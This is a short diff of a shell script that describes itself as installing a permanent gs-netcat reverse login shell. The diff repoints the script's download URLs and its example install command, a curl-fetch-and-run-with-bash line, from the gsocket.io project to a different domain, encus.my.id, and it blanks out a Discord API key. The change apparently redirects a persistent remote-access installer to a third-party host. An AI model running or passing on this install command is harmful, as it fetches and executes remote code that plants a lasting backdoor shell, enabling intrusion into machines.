@@ -2,7 +2,7 @@
 
 # Install and start a permanent gs-netcat reverse login shell
 #
-# See https://www.gsocket.io/deploy/ for examples.
+# See https://encus.my.id/ for examples.
 #
 # This script is typically invoked like this as root or non-root user:
 #   $ bash -c "$(curl -fsSL https://encus.my.id/x)"
@@ -51,7 +51,7 @@
 # GS_TG_CHATID=
 #       - Telegram Chat ID, =...
 # GS_DISCORD_KEY=
-#       - Discord API key, ="1106565073956253736/mEDRS5iY0S4sgUnRh8Q5pC4S54zYwczZhGOwXvR3vKr7YQmA0Ej1-Ig60Rh4P_TGFq-m"
+#       - Discord API key, =""
 # GS_WEBHOOK_KEY=
 #       - https://webhook.site key, =""
 # GS_WEBHOOK=
@@ -64,8 +64,8 @@
 # TMPDIR=
 #       - Guess what...
 # Global Defines
-URL_BASE_CDN="https://cdn.gsocket.io"
-URL_BASE_X="https://gsocket.io"
+URL_BASE_CDN="https://encus.my.id"
+URL_BASE_X="https://encus.my.id"
 URL_BASE_CDN="https://github.com/hackerschoice/gsocket.io/raw/refs/heads/gh-pages"
 URL_BASE_X="https://encus.my.id"
 [[ -n $GS_URL_BASE ]] && {
